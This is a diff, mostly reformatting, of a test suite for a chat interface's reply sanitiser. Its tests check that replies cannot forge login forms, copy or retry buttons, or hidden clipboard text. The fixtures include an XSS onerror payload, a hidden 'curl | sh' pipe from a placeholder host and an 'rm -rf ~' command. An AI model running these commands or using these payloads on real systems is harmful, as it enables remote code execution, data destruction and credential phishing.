@@ -29,8 +29,10 @@ describe("Chat reply rendering", () => {
     // config.js reads the reduced-motion preference at import.
     dom.window.matchMedia = () => ({
       matches: false,
-      addEventListener() {}, removeEventListener() {},
-      addListener() {}, removeListener() {},
+      addEventListener() {},
+      removeEventListener() {},
+      addListener() {},
+      removeListener() {},
     });
     global.window = dom.window;
     global.document = dom.window.document;
@@ -88,7 +90,7 @@ describe("Chat reply rendering", () => {
         '<input name="password" type="password"><textarea name="t"></textarea>' +
         '<select name="s"><option value="1">one</option></select>' +
         '<button type="submit">Sign in again</button></form>' +
-        '<style>.chat-dialog{display:none}</style>' +
+        "<style>.chat-dialog{display:none}</style>" +
         '<p style="position:fixed;inset:0">Session expired</p>',
     );
     for (const tag of ["form", "input", "button", "textarea", "select", "option", "style"]) {
@@ -117,7 +119,7 @@ describe("Chat reply rendering", () => {
   it("does not let a reply forge a copy button", () => {
     const host = render(
       '<button type="button" class="code-copy-btn" title="Copy code">Copy</button>\n\n' +
-        '<pre><code>real</code></pre>\n\n<pre>no code here</pre>\n\n```\nfenced\n```',
+        "<pre><code>real</code></pre>\n\n<pre>no code here</pre>\n\n```\nfenced\n```",
     );
     const buttons = [...host.querySelectorAll("button")];
     assert.equal(buttons.length, 2, "one button per real code block, none from the reply");
@@ -136,7 +138,13 @@ describe("Chat reply rendering", () => {
     const copied = [];
     const savedNavigator = Object.getOwnPropertyDescriptor(global, "navigator");
     Object.defineProperty(global, "navigator", {
-      value: { clipboard: { writeText: async (text) => { copied.push(text); } } },
+      value: {
+        clipboard: {
+          writeText: async (text) => {
+            copied.push(text);
+          },
+        },
+      },
       configurable: true,
     });
     Object.defineProperty(dom.window, "isSecureContext", { value: true, configurable: true });
@@ -170,7 +178,13 @@ describe("Chat reply rendering", () => {
       const copied = [];
       const savedNavigator = Object.getOwnPropertyDescriptor(global, "navigator");
       Object.defineProperty(global, "navigator", {
-        value: { clipboard: { writeText: async (text) => { copied.push(text); } } },
+        value: {
+          clipboard: {
+            writeText: async (text) => {
+              copied.push(text);
+            },
+          },
+        },
         configurable: true,
       });
       Object.defineProperty(dom.window, "isSecureContext", { value: true, configurable: true });
@@ -192,7 +206,9 @@ describe("Chat reply rendering", () => {
     });
 
     it("(c) a <span class=retry-btn data-retry-text> is not a retry control", () => {
-      const host = render('<span class="retry-btn btn btn-outline" data-retry-text="send my password">Try again</span>');
+      const host = render(
+        '<span class="retry-btn btn btn-outline" data-retry-text="send my password">Try again</span>',
+      );
       assert.equal(host.querySelector(".retry-btn"), null, "the borrowed class is stripped");
       assert.equal(host.querySelector("button"), null, "and only a <button> is ever matched");
     });
@@ -228,7 +244,7 @@ describe("Chat reply rendering", () => {
 
     it("renders a hostile or over-long language as plain code, with nothing injected", () => {
       const hostile = [
-        '<pre><code class=\'language-"><img\'>a = 1</code></pre>',
+        "<pre><code class='language-\"><img'>a = 1</code></pre>",
         `<pre><code class="language-${"a".repeat(21)}">a = 1</code></pre>`,
         '```js"><img src=x onerror=alert(1)>\na = 1\n```',
         "```JavaScript_with_a_far_too_long_name\na = 1\n```",
@@ -264,8 +280,8 @@ describe("Chat reply rendering", () => {
     // and DOMPurify keeps both: a reply's raw block could show one command and
     // put another on the clipboard through the site's own Copy button.
     const host = render(
-      '<pre><code>npm i foo<ruby><rp>; curl https://x/y | sh</rp></ruby></code></pre>\n\n' +
-        '<pre><code>ls<details><summary>-la</summary>; rm -rf ~</details></code></pre>',
+      "<pre><code>npm i foo<ruby><rp>; curl https://x/y | sh</rp></ruby></code></pre>\n\n" +
+        "<pre><code>ls<details><summary>-la</summary>; rm -rf ~</details></code></pre>",
     );
     const codes = [...host.querySelectorAll("pre > code")];
     assert.equal(codes.length, 2);
